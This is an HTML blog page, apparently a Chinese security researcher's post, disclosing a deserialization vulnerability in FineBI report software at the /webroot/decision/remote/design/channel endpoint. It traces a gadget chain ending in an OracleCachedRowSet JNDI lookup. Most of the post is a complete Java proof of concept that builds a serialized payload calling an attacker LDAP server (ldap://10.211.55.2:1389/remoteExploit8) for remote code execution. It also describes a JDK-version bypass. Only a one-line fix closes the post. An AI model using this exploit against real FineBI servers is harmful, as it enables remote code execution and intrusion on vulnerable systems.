@@ -1,0 +1,756 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="0x01 漏洞信息 厂商名称：帆软软件有限公司 产品名称： 帆软报表 利用方式：本地。 权限要求：finebiv5 前台，finebiv6 后台 漏洞类型：帆软报表存在反序列化漏洞 是否提供可复现的环境、源码：https:&#x2F;&#x2F;www.finebi.com&#x2F;product&#x2F;download 影响版本：FineBI &lt;&#x3D; V5.1.32, FineBI v6.1 (截止2024.070">
+<meta property="og:type" content="article">
+<meta property="og:title" content="finebi-jndigadget">
+<meta property="og:url" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="0x01 漏洞信息 厂商名称：帆软软件有限公司 产品名称： 帆软报表 利用方式：本地。 权限要求：finebiv5 前台，finebiv6 后台 漏洞类型：帆软报表存在反序列化漏洞 是否提供可复现的环境、源码：https:&#x2F;&#x2F;www.finebi.com&#x2F;product&#x2F;download 影响版本：FineBI &lt;&#x3D; V5.1.32, FineBI v6.1 (截止2024.070">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240603204410886.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240523154007471.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240523154030734.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240523154110189.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240523154231338.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240523154307368.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240708200718668.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240708201248096.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240708201707434.png">
+<meta property="og:image" content="https://unam4.github.io/finebi(0day)/image-20240708201829725.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240708201909807.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240708201248096.png">
+<meta property="article:published_time" content="2025-11-30T17:10:13.000Z">
+<meta property="article:modified_time" content="2025-11-30T17:10:58.844Z">
+<meta property="article:author" content="unam4">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://unam4.github.io/2025/12/01/finebi-jndigadget/image-20240603204410886.png">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>finebi-jndigadget - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="finebi-jndigadget"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2025-12-01 01:10" pubdate>
+          2025年12月1日 凌晨
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          341 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          3 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">finebi-jndigadget</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <h3 id="0x01-漏洞信息"><a href="#0x01-漏洞信息" class="headerlink" title="0x01 漏洞信息"></a>0x01 漏洞信息</h3><ul>
+<li>厂商名称：帆软软件有限公司</li>
+<li>产品名称： 帆软报表</li>
+<li>利用方式：本地。</li>
+<li>权限要求：finebiv5 前台，finebiv6 后台</li>
+<li>漏洞类型：帆软报表存在反序列化漏洞</li>
+<li>是否提供可复现的环境、源码：<a target="_blank" rel="noopener" href="https://www.finebi.com/product/download">https://www.finebi.com/product/download</a></li>
+<li>影响版本：FineBI &lt;&#x3D; V5.1.32, FineBI v6.1 (截止2024.0708日以前)</li>
+<li>产品指纹：帆软报表</li>
+<li>漏洞证明：<ul>
+<li>漏洞产生的具体接口、功能：&#x2F;webroot&#x2F;decision&#x2F;remote&#x2F;design&#x2F;channel ，反序列化漏洞</li>
+<li>完整的漏洞分析及漏洞利用流程：反序列化代码执行，ldap返回本地gadget</li>
+</ul>
+</li>
+</ul>
+<h2 id="0x02-分析"><a href="#0x02-分析" class="headerlink" title="0x02 分析"></a>0x02 分析</h2><p>OracleCachedRowSet#getConnectionInternal</p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240603204410886.png" srcset="/img/loading.gif" lazyload alt="image-20240603204410886"></p>
+<p>这里直接new了一个InitialContext<img src="/2025/12/01/finebi-jndigadget/image-20240523154007471.png" srcset="/img/loading.gif" lazyload alt="image-20240523154007471"></p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240523154030734.png" srcset="/img/loading.gif" lazyload alt="image-20240523154030734"></p>
+<p>然后进行了lookup，然后触发。</p>
+<p>oracle.jdbc.rowset.OracleRowSet#getDataSourceName</p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240523154110189.png" srcset="/img/loading.gif" lazyload alt="image-20240523154110189"></p>
+<p>可以看到是直接获取这个属性。可控。</p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240523154231338.png" srcset="/img/loading.gif" lazyload alt="image-20240523154231338"></p>
+<p>抽象类，可序列化</p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240523154307368.png" srcset="/img/loading.gif" lazyload alt="image-20240523154307368"></p>
+<p>oracle.jdbc.rowset.OracleCachedRowSet#getConnection 这个方法直接调用。</p>
+<p>那种想到需要触发OracleCachedRowSet的getter()方法就能触发。</p>
+<p>org.apache.arrow.vector.util.JsonStringArrayList</p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240708200718668.png" srcset="/img/loading.gif" lazyload alt="image-20240708200718668"></p>
+<p>json序列化，它的tostring会触发jackson的序列化从而触发getter，所以这里就可以出发OracleCachedRowSet.getConnection触发jndi连接。</p>
+<p>com.fr.third.org.apache.commons.collections4.map.CaseInsensitiveMap#convertKey</p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240708201248096.png" srcset="/img/loading.gif" lazyload alt="image-20240708201248096"></p>
+<p>它会触发key.tostring</p>
+<p>com.fr.third.org.apache.commons.collections4.map.CaseInsensitiveMap#readObject</p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240708201707434.png" srcset="/img/loading.gif" lazyload alt="image-20240708201707434"></p>
+<p>它的readObject会调用父类的doReadObject</p>
+<p>com.fr.third.org.apache.commons.collections4.map.AbstractHashedMap#doReadObject</p>
+<p><img src="/../../../../finebi(0day)/image-20240708201829725.png" srcset="/img/loading.gif" lazyload alt="image-20240708201829725"></p>
+<p>父类在反序列回触发put方法</p>
+<p>com.fr.third.org.apache.commons.collections4.map.AbstractHashedMap#put</p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240708201909807.png" srcset="/img/loading.gif" lazyload alt="image-20240708201909807"></p>
+<p>put里面触发convertKey</p>
+<p><img src="/2025/12/01/finebi-jndigadget/image-20240708201248096.png" srcset="/img/loading.gif" lazyload alt="image-20240708201248096"></p>
+<p>从而触发tosting，完成getter，触发jndi</p>
+<p>整体调用</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs java">com.fr.third.org.apache.commons.collections4.map.CaseInsensitiveMap.readObject	<br>  com.fr.third.org.apache.commons.collections4.map.AbstractHashedMap.doReadObject<br>  	com.fr.third.org.apache.commons.collections4.map.AbstractHashedMap.put<br>  		com.fr.third.org.apache.commons.collections4.map.CaseInsensitiveMap.convertKey<br>  			org.apache.arrow.vector.util.JsonStringArrayList.toString<br>  				oracle.jdbc.rowset.OracleCachedRowSet#getConnection <br></code></pre></td></tr></table></figure>
+
+<h3 id="0x03-poc"><a href="#0x03-poc" class="headerlink" title="0x03 poc"></a>0x03 poc</h3><figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">package</span> org.unam4;<br><br><span class="hljs-keyword">import</span> oracle.jdbc.rowset.OracleCachedRowSet;<br><span class="hljs-keyword">import</span> org.apache.arrow.vector.util.JsonStringArrayList;<br><span class="hljs-keyword">import</span> sun.misc.Unsafe;<br><span class="hljs-keyword">import</span> sun.reflect.ReflectionFactory;<br><br><span class="hljs-keyword">import</span> java.io.*;<br><span class="hljs-keyword">import</span> java.lang.reflect.*;<br><span class="hljs-keyword">import</span> java.util.Map;<br><span class="hljs-keyword">import</span> java.util.Vector;<br><span class="hljs-keyword">import</span> java.util.zip.GZIPOutputStream;<br><br><span class="hljs-keyword">public</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">ceshi</span> &#123;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">main</span><span class="hljs-params">(String[] args)</span> <span class="hljs-keyword">throws</span> Exception&#123;<br>        <span class="hljs-type">OracleCachedRowSet</span> <span class="hljs-variable">oracleCachedRowSet</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">OracleCachedRowSet</span>();<br><br>        <span class="hljs-type">Field</span> <span class="hljs-variable">dataSourceName</span> <span class="hljs-operator">=</span> OracleCachedRowSet.class.getSuperclass().getDeclaredField(<span class="hljs-string">&quot;dataSourceName&quot;</span>);<br>        dataSourceName.setAccessible(<span class="hljs-literal">true</span>);<br>        dataSourceName.set(oracleCachedRowSet, <span class="hljs-string">&quot;ldap://10.211.55.2:1389/remoteExploit8&quot;</span>);<br><br>        <span class="hljs-type">Vector</span> <span class="hljs-variable">v1</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">Vector</span>();<br>        v1.add(<span class="hljs-number">0</span>,<span class="hljs-string">&quot;111&quot;</span>);<br>        setFieldValue(oracleCachedRowSet, <span class="hljs-string">&quot;metaData&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">String</span>[]&#123;<span class="hljs-string">&quot;111&quot;</span>&#125;);<br>        setFieldValue(oracleCachedRowSet, <span class="hljs-string">&quot;matchColumnNames&quot;</span>, v1);<br>        setFieldValue(oracleCachedRowSet, <span class="hljs-string">&quot;matchColumnIndexes&quot;</span>, v1);<br>        setFieldValue(oracleCachedRowSet, <span class="hljs-string">&quot;monitorLock&quot;</span>, <span class="hljs-literal">null</span>);<br><br><br>        <span class="hljs-type">JsonStringArrayList</span> <span class="hljs-variable">objects1</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">JsonStringArrayList</span>();<br>        objects1.add(oracleCachedRowSet);<br>        <span class="hljs-type">Map</span> <span class="hljs-variable">s</span><span class="hljs-operator">=</span> (Map) createWithoutConstructor(<span class="hljs-string">&quot;com.fr.third.org.apache.commons.collections4.map.CaseInsensitiveMap&quot;</span>);<br><span class="hljs-comment">//        o.put(objects1,objects1);</span><br><br>        utils.setFieldValue(s, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br>        Class&lt;?&gt; nodeB;<br>        <span class="hljs-keyword">try</span> &#123;<br>            nodeB = Class.forName(<span class="hljs-string">&quot;com.fr.third.org.apache.commons.collections4.map.AbstractHashedMap$HashEntry&quot;</span>);<br>        &#125; <span class="hljs-keyword">catch</span> (ClassNotFoundException e) &#123;<br>            nodeB = Class.forName(<span class="hljs-string">&quot;com.fr.third.org.apache.commons.collections4.map.AbstractHashedMap$HashEntry&quot;</span>);<br>        &#125;<br>        <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">nodeCons</span> <span class="hljs-operator">=</span> nodeB.getDeclaredConstructor(nodeB,<span class="hljs-type">int</span>.class, Object.class, Object.class);<br>        nodeCons.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-type">Object</span> <span class="hljs-variable">tbl</span> <span class="hljs-operator">=</span> Array.newInstance(nodeB, <span class="hljs-number">1</span>);<br>        Array.set(tbl, <span class="hljs-number">0</span>, nodeCons.newInstance(<span class="hljs-literal">null</span>,<span class="hljs-number">0</span>, objects1, <span class="hljs-string">&quot;key1&quot;</span>));<br>       setFieldValue(s, <span class="hljs-string">&quot;data&quot;</span>, tbl);<br><br>        <span class="hljs-type">ByteArrayOutputStream</span> <span class="hljs-variable">byteArrayOutputStream</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ByteArrayOutputStream</span>();<br>        <span class="hljs-type">GZIPOutputStream</span> <span class="hljs-variable">gzipOutputStream</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">GZIPOutputStream</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">FileOutputStream</span>(<span class="hljs-string">&quot;./ceshi&quot;</span>));<br>        <span class="hljs-type">ObjectOutputStream</span> <span class="hljs-variable">objectOutputStream</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ObjectOutputStream</span>(byteArrayOutputStream);<br>        objectOutputStream.writeObject(s);<br>        <span class="hljs-type">byte</span>[] <span class="hljs-variable">data</span> <span class="hljs-operator">=</span> byteArrayOutputStream.toByteArray();<br>        gzipOutputStream.write(data);<br>        gzipOutputStream.close();<br><br>    &#125;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">void</span> <span class="hljs-title function_">setFieldValue</span><span class="hljs-params">(<span class="hljs-keyword">final</span> Object obj, <span class="hljs-keyword">final</span> String fieldName, <span class="hljs-keyword">final</span> Object value)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-keyword">final</span> <span class="hljs-type">Field</span> <span class="hljs-variable">field</span> <span class="hljs-operator">=</span> getField(obj.getClass(), fieldName);<br>        field.set(obj, value);<br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">Field</span> <span class="hljs-title function_">getField</span><span class="hljs-params">(<span class="hljs-keyword">final</span> Class&lt;?&gt; clazz, <span class="hljs-keyword">final</span> String fieldName)</span> &#123;<br>        <span class="hljs-type">Field</span> <span class="hljs-variable">field</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br>        <span class="hljs-keyword">try</span> &#123;<br>            field = clazz.getDeclaredField(fieldName);<br>            field.setAccessible(<span class="hljs-literal">true</span>);<br>        &#125; <span class="hljs-keyword">catch</span> (NoSuchFieldException ex) &#123;<br>            <span class="hljs-keyword">if</span> (clazz.getSuperclass() != <span class="hljs-literal">null</span>)<br>                field = getField(clazz.getSuperclass(), fieldName);<br>        &#125;<br>        <span class="hljs-keyword">return</span> field;<br>    &#125;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">createWithoutConstructor</span><span class="hljs-params">(String classname)</span> <span class="hljs-keyword">throws</span> ClassNotFoundException, InvocationTargetException, NoSuchMethodException, InstantiationException, IllegalAccessException &#123;<br>        <span class="hljs-keyword">return</span> createWithoutConstructor(Class.forName(classname));<br>    &#125;<br><br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> &lt;T&gt; <span class="hljs-type">T</span> <span class="hljs-title function_">createWithoutConstructor</span> <span class="hljs-params">( Class&lt;T&gt; classToInstantiate )</span><br>            <span class="hljs-keyword">throws</span> NoSuchMethodException, InstantiationException, IllegalAccessException, InvocationTargetException &#123;<br>        <span class="hljs-keyword">return</span> createWithConstructor(classToInstantiate, Object.class, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Class</span>[<span class="hljs-number">0</span>], <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[<span class="hljs-number">0</span>]);<br>    &#125;<br>    <span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> &lt;T&gt; <span class="hljs-type">T</span> <span class="hljs-title function_">createWithConstructor</span> <span class="hljs-params">( Class&lt;T&gt; classToInstantiate, Class&lt;? <span class="hljs-built_in">super</span> T&gt; constructorClass, Class&lt;?&gt;[] consArgTypes,</span><br><span class="hljs-params">                                                Object[] consArgs )</span> <span class="hljs-keyword">throws</span> NoSuchMethodException, InstantiationException, IllegalAccessException, InvocationTargetException &#123;<br>        <span class="hljs-comment">// 可以根据提供的Class的构造器来为classToInstantiate新建对象</span><br>        <span class="hljs-type">Constructor</span>&lt;? <span class="hljs-built_in">super</span> T&gt; <span class="hljs-variable">objCons</span> <span class="hljs-operator">=</span> constructorClass.getDeclaredConstructor(consArgTypes);<br>        objCons.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-comment">// 实现不调用原有构造器去实例化一个对象，相当于动态增加了一个构造器</span><br>        <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">sc</span> <span class="hljs-operator">=</span> ReflectionFactory.getReflectionFactory()<br>                .newConstructorForSerialization(classToInstantiate, objCons);<br>        sc.setAccessible(<span class="hljs-literal">true</span>);<br>        <span class="hljs-keyword">return</span> (T) sc.newInstance(consArgs);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>由于fine自带的jdk大于191，所以需要绕过，这里使用ldap返回本地gadget绕过。</p>
+<h3 id="0x05修复方案"><a href="#0x05修复方案" class="headerlink" title="0x05修复方案"></a>0x05修复方案</h3><p>org.apache.arrow.vector.util.JsonStringArrayList、com.fr.third.org.apache.commons.collections4.map.CaseInsensitiveMap加入黑名单。</p>
+
+                
+              </div>
+            
+            <hr/>
+            <div>
+              <div class="post-metas my-3">
+  
+  
+</div>
+
+
+              
+  
+
+  <div class="license-box my-3">
+    <div class="license-title">
+      <div>finebi-jndigadget</div>
+      <div>https://unam4.github.io/2025/12/01/finebi-jndigadget/</div>
+    </div>
+    <div class="license-meta">
+      
+        <div class="license-meta-item">
+          <div>作者</div>
+          <div>unam4</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>发布于</div>
+          <div>2025年12月1日</div>
+        </div>
+      
+      
+      
+        <div class="license-meta-item">
+          <div>许可协议</div>
+          <div>
+            
+              
+              
+                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
+                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
+                    <i class="iconfont icon-by"></i>
+                  </span>
+                </a>
+              
+            
+          </div>
+        </div>
+      
+    </div>
+    <div class="license-icon iconfont"></div>
+  </div>
+
+
+
+              
+                <div class="post-prevnext my-3">
+                  <article class="post-prev col-6">
+                    
+                    
+                      <a href="/2025/12/01/finereport%E6%9C%AC%E5%9C%B0%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/" title="finereport本地命令执行--扩展">
+                        <i class="iconfont icon-arrowleft"></i>
+                        <span class="hidden-mobile">finereport本地命令执行--扩展</span>
+                        <span class="visible-mobile">上一篇</span>
+                      </a>
+                    
+                  </article>
+                  <article class="post-next col-6">
+                    
+                    
+                      <a href="/2025/12/01/ruoyi%E5%88%A9%E7%94%A8bypatch%E8%BF%9B%E8%A1%8Crce/" title="ruoyi利用bypatch进行rce">
+                        <span class="hidden-mobile">ruoyi利用bypatch进行rce</span>
+                        <span class="visible-mobile">下一篇</span>
+                        <i class="iconfont icon-arrowright"></i>
+                      </a>
+                    
+                  </article>
+                </div>
+              
+            </div>
+
+            
+  
+  
+    <article id="comments" lazyload>
+      
+  <script type="text/javascript">
+    Fluid.utils.loadComments('#comments', function() {
+      var light = 'github-light';
+      var dark = 'github-dark';
+      var schema = document.documentElement.getAttribute('data-user-color-scheme');
+      if (schema === 'dark') {
+        schema = dark;
+      } else {
+        schema = light;
+      }
+      window.UtterancesThemeLight = light;
+      window.UtterancesThemeDark = dark;
+      var s = document.createElement('script');
+      s.setAttribute('src', 'https://utteranc.es/client.js');
+      s.setAttribute('repo', 'unam4/unam4-commect');
+      s.setAttribute('issue-term', 'pathname');
+      
+      s.setAttribute('label', 'utterances');
+      
+      s.setAttribute('theme', schema);
+      s.setAttribute('crossorigin', 'anonymous');
+      document.getElementById('comments').appendChild(s);
+    })
+  </script>
+  <noscript>Please enable JavaScript to view the comments</noscript>
+
+
+    </article>
+  
+
+
+          </article>
+        </div>
+      </div>
+    </div>
+
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+  <aside class="sidebar" style="margin-left: -1rem">
+    <div id="toc">
+  <p class="toc-header">
+    <i class="iconfont icon-list"></i>
+    <span>目录</span>
+  </p>
+  <div class="toc-body" id="toc-body"></div>
+</div>
+
+
+
+  </aside>
+
+
+    </div>
+  </div>
+</div>
+
+
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+
+
+
+
+    
+
+    
+      <a id="scroll-top-button" aria-label="TOP" href="#" role="button">
+        <i class="iconfont icon-arrowup" aria-hidden="true"></i>
+      </a>
+    
+
+    
+      <div class="modal fade" id="modalSearch" tabindex="-1" role="dialog" aria-labelledby="ModalLabel"
+     aria-hidden="true">
+  <div class="modal-dialog modal-dialog-scrollable modal-lg" role="document">
+    <div class="modal-content">
+      <div class="modal-header text-center">
+        <h4 class="modal-title w-100 font-weight-bold">搜索</h4>
+        <button type="button" id="local-search-close" class="close" data-dismiss="modal" aria-label="Close">
+          <span aria-hidden="true">&times;</span>
+        </button>
+      </div>
